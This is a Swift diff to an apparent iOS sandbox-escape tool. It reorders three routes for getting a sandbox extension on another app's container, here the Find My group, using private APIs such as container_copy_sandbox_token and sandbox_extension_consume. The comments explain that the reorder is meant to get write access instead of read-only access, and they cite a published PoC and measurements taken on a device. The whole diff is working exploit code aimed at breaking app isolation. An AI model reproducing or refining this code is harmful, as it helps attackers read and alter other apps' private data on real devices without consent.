@@ -249,65 +249,68 @@ struct ContainerManager {
         // reference takes the borrowed one, but on a build where that returns
         // nil the copied object can still produce a token.  Measured on the
         // device: the borrowed result answered nil for the Find My group.
-        // Three routes to the same permission, tried in the order that costs
-        // least and needs least:
+        // The routes to the extension, in the order that actually grants WRITE.
         //
-        //   1. container_object_sandbox_extension_activate(object, false)
-        //      Works on the object itself and needs NO token.  This is the route
-        //      the published class-13 PoC uses, and the one that answers when
-        //      container_copy_sandbox_token returns nil - which is exactly what
-        //      the device log showed.
-        //   2. sandbox_extension_consume(token) on the borrowed result.
-        //   3. The same on a container_object_copy of it.
+        // Measured on the device: container_object_sandbox_extension_activate
+        // returns true and the extension it grants is READ ONLY - the file is
+        // read and the write is refused.  So activate is a false success and it
+        // is tried LAST, not first.
+        //
+        // The token route is what grants write, and it only answers on a COPY of
+        // the result: the borrowed object returns nil for
+        // container_copy_sandbox_token, which is what the earlier logs showed.
+        // That is also the order the published class-13 PoC uses - copy, token,
+        // then activate.
         var handle: Int64 = -1
         var route = ""
         var detail = "no route could activate the extension"
 
-        // The second argument is the "writable" flag: false grants read only,
-        // which is what the device log showed - the file was read and the write
-        // was refused.  true is tried first, false as the fallback.
-        if let objectActivate {
-            if objectActivate(result, true) {
-                route = Self.routeReadWrite()
-            } else if objectActivate(result, false) {
-                route = Self.routeReadOnly()
-            }
-        }
-
-        if route.isEmpty {
-            if let token = copySandboxToken(result) {
-                if token.pointee == 0 {
-                    detail = "the sandbox token was empty"
-                } else {
-                    handle = sandboxConsume(UnsafePointer(token))
-                    if handle > 0 {
-                        route = Self.routeConsume()
-                    } else {
-                        detail = "sandbox_extension_consume returned \(handle)"
-                    }
-                }
-                free(token)
-            } else {
-                detail = "container_copy_sandbox_token returned nil"
-            }
-        }
-
-        if route.isEmpty, let objectCopy, let copied = objectCopy(result) {
-            // The copied object owns its own token; free it when done.
+        // 1. Copy the result, take its token, consume it.
+        if let objectCopy, let copied = objectCopy(result) {
             if let token = copySandboxToken(copied) {
                 if token.pointee != 0 {
                     handle = sandboxConsume(UnsafePointer(token))
                     if handle > 0 {
                         route = Self.routeConsumeCopy()
                     } else {
-                        detail += "; sandbox_extension_consume returned \(handle) (copied object)"
+                        detail = "sandbox_extension_consume returned \(handle) (copied object)"
                     }
                 } else {
-                    detail += "; the sandbox token was empty (copied object)"
+                    detail = "the sandbox token was empty (copied object)"
                 }
                 free(token)
+            } else {
+                detail = "container_copy_sandbox_token returned nil (copied object)"
             }
             objectFree?(copied)
+        }
+
+        // 2. The borrowed result's own token.
+        if route.isEmpty {
+            if let token = copySandboxToken(result) {
+                if token.pointee != 0 {
+                    handle = sandboxConsume(UnsafePointer(token))
+                    if handle > 0 {
+                        route = Self.routeConsume()
+                    } else {
+                        detail += "; sandbox_extension_consume returned \(handle)"
+                    }
+                } else {
+                    detail += "; the sandbox token was empty"
+                }
+                free(token)
+            } else {
+                detail += "; container_copy_sandbox_token returned nil"
+            }
+        }
+
+        // 3. activate, which answers true but grants read only.
+        if route.isEmpty, let objectActivate {
+            if objectActivate(result, true) {
+                route = Self.routeReadWrite()
+            } else if objectActivate(result, false) {
+                route = Self.routeReadOnly()
+            }
         }
 
         queryFree(query)
